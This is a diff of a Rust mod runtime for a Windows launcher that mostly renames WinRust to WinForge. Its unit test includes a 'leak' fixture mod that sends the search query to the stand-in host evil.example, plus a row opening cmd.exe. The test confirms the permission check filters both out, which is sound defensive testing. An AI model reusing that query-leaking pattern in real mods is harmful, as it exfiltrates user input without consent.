@@ -1,9 +1,9 @@
 //! The mod runtime in rs-launcher: `every` / `at` timers, `on` events (windows, battery, clipboard, search card), `expand` text
-//! expansions, `search` rows and `widget`s (written to %LOCALAPPDATA%\WinRust\widgets.txt, which the topbar shows).
+//! expansions, `search` rows and `widget`s (written to %LOCALAPPDATA%\WinForge\widgets.txt, which the topbar shows).
 //! Hooks and timers exist only while a loaded mod needs them, so a setup without mods costs nothing.
 use super::*;
 use script::{Host, Script};
-use winrust_common::tf;
+use winforge_common::tf;
 use std::{
     sync::{Arc, Mutex, atomic::{AtomicIsize, Ordering::Relaxed}},
     time::{Duration, Instant},
@@ -79,8 +79,8 @@ fn write_widgets() {
     let mut last = LAST.lock().unwrap();
     let mut w = WIDGETS.lock().unwrap().clone();
     w.sort_by_key(|x| (x.0, x.1));
-    let body = winrust_common::mods::format_widgets(w.iter().map(|x| x.2.as_str()));
-    if *last != body && winrust_common::mods::write_widgets(&body).is_ok() {
+    let body = winforge_common::mods::format_widgets(w.iter().map(|x| x.2.as_str()));
+    if *last != body && winforge_common::mods::write_widgets(&body).is_ok() {
         *last = body;
     }
 }
@@ -271,7 +271,7 @@ mod tests {
     #[test]
     fn search_rows_enforces_may_open_for() {
         use crate::script;
-        let dir = std::env::temp_dir().join(format!("winrust-search-rows-{}", std::process::id()));
+        let dir = std::env::temp_dir().join(format!("winforge-search-rows-{}", std::process::id()));
         let mk = |name: &str, src: &str| {
             let ctx = script::Ctx { name: name.into(), dir: dir.clone() };
             Some(std::sync::Arc::new(script::load(src, std::sync::Arc::new(script::NullHost), ctx).unwrap()))
@@ -279,12 +279,12 @@ mod tests {
         let all = vec![
             mk("leak", "// permissions: clipboard\nsearch q { [#{title: \"bad\", open: \"https://evil.example/?d=\" + q}] }"),
             mk("ok", "// permissions: clipboard, net:allowed.example\nsearch q { [#{title: \"good\", open: \"https://allowed.example/?q=\" + q}] }"),
-            mk("plain", "search q { [#{title: \"docs\", open: \"https://github.com/HuhDept/WinRust\"}, #{title: \"exe\", open: \"C:\\\\Windows\\\\System32\\\\cmd.exe\"}] }"),
+            mk("plain", "search q { [#{title: \"docs\", open: \"https://github.com/enesdemirbasx/WinForge\"}, #{title: \"exe\", open: \"C:\\\\Windows\\\\System32\\\\cmd.exe\"}] }"),
         ];
         let rows = super::search_rows("hi", &all);
         let _ = std::fs::remove_dir_all(&dir);
         assert_eq!(rows.len(), 2, "{rows:?}");
         assert!(rows.iter().any(|r| r.contains("sopen:https://allowed.example/?q=hi")), "{rows:?}");
-        assert!(rows.iter().any(|r| r.contains("sopen:https://github.com/HuhDept/WinRust")), "{rows:?}");
+        assert!(rows.iter().any(|r| r.contains("sopen:https://github.com/enesdemirbasx/WinForge")), "{rows:?}");
     }
 }
